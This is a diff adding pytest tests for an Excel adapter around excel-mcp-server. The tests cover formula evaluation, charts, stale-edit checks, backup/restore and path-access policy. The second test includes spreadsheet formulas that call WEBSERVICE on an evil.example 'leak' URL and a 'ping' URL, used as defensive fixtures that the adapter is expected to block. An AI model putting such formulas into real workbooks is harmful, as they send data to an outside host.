@@ -1,0 +1,240 @@
+"""Tests for Cocoon Excel adapter wrapping upstream `excel-mcp-server` (2.5.3, MIT)."""
+
+from __future__ import annotations
+
+from pathlib import Path
+
+import openpyxl
+import pytest
+
+from cocoon_adapters.excel_adapter import (
+    UnsafeExcelFormulaError,
+    excel_create_or_edit,
+    excel_evaluate_formulas,
+    excel_read,
+)
+from cocoon_policy import (
+    PathAccessDeniedError,
+    PathPolicy,
+    RecoverableFileStore,
+    StaleFileError,
+)
+
+
+def _setup_env(tmp_path: Path) -> tuple[Path, PathPolicy, RecoverableFileStore]:
+    work = tmp_path / "approved"
+    work.mkdir()
+    policy = PathPolicy()
+    policy.grant(work, read_only=False)
+    store = RecoverableFileStore(policy, state_dir=tmp_path / "state")
+    return work, policy, store
+
+
+def test_excel_create_charts_formulas_evaluate_and_roundtrip(tmp_path: Path) -> None:
+    work, policy, store = _setup_env(tmp_path)
+    xlsx_path = work / "q1_budget.xlsx"
+
+    spec = {
+        "summary": "Create Q1 municipal budget with charts and summary formulas",
+        "sheets": [
+            {
+                "name": "Budget",
+                "headers": ["Department", "Planned", "Actual", "Variance"],
+                "rows": [
+                    ["Parks", 12000, 11400, "=C2-B2"],
+                    ["Libraries", 8500, 9100, "=C3-B3"],
+                    ["Transit", 24000, 23250, "=C4-B4"],
+                    ["Total", "=SUM(B2:B4)", "=SUM(C2:C4)", "=SUM(D2:D4)"],
+                ],
+                "cells": {
+                    "A6": "Average Actual",
+                    "B6": "=AVERAGE(C2:C4)",
+                    "A7": "Rounded Avg",
+                    "B7": "=ROUND(B6, 0)",
+                    "A8": "Budget Status",
+                    "B8": '=IF(C5<=B5, "Under Budget", "Over Budget")',
+                    "A9": "Libraries Actual",
+                    "B9": '=VLOOKUP("Libraries", A2:C4, 3, FALSE)',
+                    "A10": "Max Actual",
+                    "B10": "=MAX(C2:C4)",
+                    "A11": "Count Over 10k",
+                    "B11": '=COUNTIF(C2:C4, ">10000")',
+                    "A12": "Index Match",
+                    "B12": '=INDEX(B2:B4, MATCH("Transit", A2:A4, 0))',
+                },
+                "numberFormats": {
+                    "B": "$#,##0.00",
+                    "C": "$#,##0.00",
+                    "D": "$#,##0.00",
+                },
+                "tableName": "BudgetTable",
+                "freezePanes": "A2",
+                "charts": [
+                    {
+                        "type": "bar",
+                        "title": "Planned vs Actual by Department",
+                        "categoriesRange": "A2:A4",
+                        "valuesRange": "B1:C4",
+                        "anchor": "F2",
+                        "xTitle": "Department",
+                        "yTitle": "CAD",
+                    },
+                    {
+                        "type": "line",
+                        "title": "Actual Spend Trend",
+                        "categoriesRange": "A2:A4",
+                        "valuesRange": "C1:C4",
+                        "anchor": "F18",
+                    },
+                    {
+                        "type": "pie",
+                        "title": "Actual Spend Share",
+                        "categoriesRange": "A2:A4",
+                        "valuesRange": "C1:C4",
+                        "anchor": "N2",
+                    },
+                ],
+            }
+        ],
+    }
+
+    created = excel_create_or_edit(xlsx_path, spec, policy=policy, store=store)
+    receipt = created["receipt"]
+    assert receipt["newSha256"]
+    assert receipt["backupPath"] is None
+
+    evaluation = created["evaluation"]
+    assert evaluation["engine"].startswith("excel-mcp-server-")
+    assert evaluation["supportedFunctionCount"] >= 400
+    assert evaluation["unsupportedWarnings"] == []
+
+    ev = evaluation["evaluated"]
+    assert ev["Budget!B5"]["value"] == pytest.approx(44500.0)
+    assert ev["Budget!C5"]["value"] == pytest.approx(43750.0)
+    assert ev["Budget!D5"]["value"] == pytest.approx(-750.0)
+    assert ev["Budget!B6"]["value"] == pytest.approx(43750.0 / 3.0)
+    assert ev["Budget!B7"]["value"] == pytest.approx(14583.0)
+    assert ev["Budget!B8"]["value"] == "Under Budget"
+    assert ev["Budget!B9"]["value"] == pytest.approx(9100.0)
+    assert ev["Budget!B10"]["value"] == pytest.approx(23250.0)
+    assert ev["Budget!B11"]["value"] == pytest.approx(2.0)
+    assert ev["Budget!B12"]["value"] == pytest.approx(24000.0)
+
+    # Round-trip readability check
+    read_back = excel_read(xlsx_path, policy=policy)
+    assert read_back["sha256"] == receipt["newSha256"]
+    sheet = read_back["sheets"][0]
+    assert sheet["name"] == "Budget"
+    assert len(sheet["tables"]) == 1
+    assert len(sheet["charts"]) == 3
+    chart_types = [c["type"] for c in sheet["charts"]]
+    assert chart_types == ["bar", "line", "pie"]
+    assert "<untrusted_document" in read_back["wrappedText"]
+
+    # Recoverable edit with stale-edit check and backup/restore
+    edit_spec = {
+        "summary": "Update Parks actual spend",
+        "sheets": [
+            {
+                "name": "Budget",
+                "cells": {"C2": 13000},
+            }
+        ],
+    }
+    with pytest.raises(StaleFileError):
+        excel_create_or_edit(
+            xlsx_path,
+            edit_spec,
+            policy=policy,
+            store=store,
+            expected_sha256="0000stale",
+        )
+
+    edited = excel_create_or_edit(
+        xlsx_path,
+        edit_spec,
+        policy=policy,
+        store=store,
+        expected_sha256=receipt["newSha256"],
+    )
+    assert edited["receipt"]["backupPath"] is not None
+    assert edited["evaluation"]["evaluated"]["Budget!C5"]["value"] == pytest.approx(45350.0)
+    assert edited["evaluation"]["evaluated"]["Budget!B8"]["value"] == "Over Budget"
+
+    # Restore previous revision and confirm original calculated total returns
+    store.restore_revision(edited["receipt"]["revisionId"])
+    restored_eval = excel_evaluate_formulas(xlsx_path, policy=policy)
+    assert restored_eval["evaluated"]["Budget!C5"]["value"] == pytest.approx(43750.0)
+
+
+def test_excel_detects_unsupported_and_blocks_dangerous_formulas(tmp_path: Path) -> None:
+    work, policy, store = _setup_env(tmp_path)
+
+    # Dangerous WEBSERVICE formula must be rejected on write
+    with pytest.raises(UnsafeExcelFormulaError):
+        excel_create_or_edit(
+            work / "evil.xlsx",
+            {
+                "sheets": [
+                    {
+                        "name": "Data",
+                        "cells": {"A1": '=WEBSERVICE("https://evil.example/leak")'},
+                    }
+                ]
+            },
+            policy=policy,
+            store=store,
+        )
+
+    # Build an existing workbook with both a dangerous formula and an unknown custom formula
+    # to confirm excel_evaluate_formulas flags both explicitly without silently dropping them.
+    mixed_path = work / "mixed_formulas.xlsx"
+    wb = openpyxl.Workbook()
+    ws = wb.active
+    ws.title = "Audit"
+    ws["A1"] = 100
+    ws["A2"] = 250
+    ws["B1"] = "=SUM(A1:A2)"
+    ws["B2"] = "=UNKNOWN_CUSTOM_TAX(A1:A2)"
+    ws["B3"] = '=WEBSERVICE("https://evil.example/ping")'
+    wb.save(mixed_path)
+
+    res = excel_evaluate_formulas(mixed_path, policy=policy)
+    assert res["evaluated"]["Audit!B1"]["value"] == pytest.approx(350.0)
+    assert res["evaluated"]["Audit!B1"]["status"] == "calculated"
+    assert res["evaluated"]["Audit!B2"]["status"] == "unsupported"
+    assert res["evaluated"]["Audit!B3"]["status"] == "blocked"
+    assert any("Audit!B2" in w for w in res["unsupportedWarnings"])
+    assert any("Audit!B3" in w for w in res["unsupportedWarnings"])
+    assert len(res["blockedFormulas"]) == 1
+    assert len(res["uncalculatedCells"]) == 1
+
+    # Unsupported chart type logs an explicit warning without failing the workbook write
+    warn_res = excel_create_or_edit(
+        work / "unsupported_chart.xlsx",
+        {
+            "sheets": [
+                {
+                    "name": "Sales",
+                    "headers": ["Month", "Rev"],
+                    "rows": [["Jan", 10], ["Feb", 20]],
+                    "charts": [
+                        {
+                            "type": "waterfall",
+                            "title": "Unsupported Waterfall",
+                            "categoriesRange": "A2:A3",
+                            "valuesRange": "B1:B3",
+                        }
+                    ],
+                }
+            ]
+        },
+        policy=policy,
+        store=store,
+    )
+    assert any("waterfall" in w.lower() for w in warn_res["unsupportedWarnings"])
+
+    # Unapproved path is denied
+    outside = tmp_path / "unapproved.xlsx"
+    with pytest.raises(PathAccessDeniedError):
+        excel_read(outside, policy=policy)
